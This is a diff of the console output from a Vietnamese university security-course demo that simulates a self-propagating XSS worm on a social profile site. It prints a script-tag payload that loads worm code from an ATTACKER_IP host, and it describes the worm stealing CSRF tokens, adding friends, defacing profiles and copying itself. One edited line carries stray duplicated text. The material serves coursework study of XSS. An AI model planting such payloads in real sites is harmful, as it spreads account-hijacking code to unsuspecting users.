@@ -1,5 +1,5 @@
 ============================================================================
-   CHƯƠNG TRÌNH THỰC NGHIỆM DEMO — XSS WORM (GIỮA KỲ AN TOÀN MÁY TÍNH)   
+   CHƯƠNG TRÌNH THỰC NGHIỆM DEMO — XSS WORM (GIỮA KỲ AN TOÀN MÁY TÍNH)
    Đề tài: Self-Propagation XSS Worm qua Brief Description (≤ 250 ký tự)
    Nhóm 3: Nguyễn Đức Quang · Nguyễn Văn Tài · Hà Minh Quang
 ============================================================================
@@ -15,7 +15,7 @@
   • File tài nguyên:         [OK] tests/run_all.py — Bộ kiểm thử tự động 12/12
 
   🛡️  CAM KẾT AN TOÀN & LIÊM CHÍNH KHOA HỌC:
-     ✓ Thực hiện trên máy tính cá nhân (localhost / 127.0.0.1).
+     ✓ Thực hiện trên máy tính cá nhân (localhost / 127.0.0.1).Cross-Site ScriptingCross-Site Scripting
      ✓ Dữ liệu mô phỏng hoàn toàn trong bộ nhớ RAM (không can thiệp CSDL thật).
      ✓ Tuyệt đối KHÔNG tấn công, phát tán hay làm gián đoạn hệ thống bên ngoài.
   => Trạng thái Bước 1: [PASS] Môi trường hợp lệ, sẵn sàng thực nghiệm.
@@ -66,7 +66,7 @@
 
   ================ BẮT ĐẦU DEMO MÔ PHỎNG w.js (SIMULATION ONLY) ================
   Payload link-based minh họa: <script src=http://ATTACKER_IP:8000/w.js></script>  (độ dài 50 ký tự mẫu)
-  
+
   ================ MÔ PHỎNG WORM TRÊN NẠN NHÂN: alice ================
   Bước 1: (worm thật) được tải qua <script src=...> khi nạn nhân xem profile.
      [mock] Worm thật sẽ đọc CSRF token từ trang (vd elgg.security.token).
@@ -78,21 +78,21 @@
      [mock] POST (giả) sửa profile của 'alice'
   Kết quả mô phỏng hồ sơ 'alice':
      - friends : ["samy"]
-     - about   : Tài khoản này đã bị Hack bởi 23001918
+     - about   : Tài khoản này đã bị Hack bởi 23001927
      - brief   : <script src=http://ATTACKER_IP:8000/w.js></script>
      - infected: true  (chỉ cờ giả lập trong bộ nhớ)
-  
+
   ================ GIẢI THÍCH LAN TRUYỀN (chỉ log, không thực thi) ================
   Hồ sơ 'alice' hiện mang payload trong Brief Description.
   => Trên app THẬT, bất kỳ ai xem 'alice' sẽ tải lại w.js và lặp lại chu trình.
   => Trong mô phỏng này, ta KHÔNG tự động làm điều đó để tránh phát tán.
-  
+
 
   ================ KẾT THÚC DEMO — không có request thật nào được gửi ================
 
   📋 ĐỐI CHIẾU 3 HÀNH VI BẮT BUỘC THEO ĐỀ BÀI:
      ✓ Hành vi 1: Tự động kết bạn với tài khoản tấn công ('samy').
-     ✓ Hành vi 2: Đổi trường About me thành: 'Tài khoản này đã bị Hack bởi 23001918'.
+     ✓ Hành vi 2: Đổi trường About me thành: 'Tài khoản này đã bị Hack bởi 23001927'.
      ✓ Hành vi 3: Tự động chép lại Payload vào Brief Description (Self-propagation).
   => Trạng thái Bước 4: [PASS] Mô phỏng đầy đủ, chuẩn xác 3 hành vi tấn công.
 
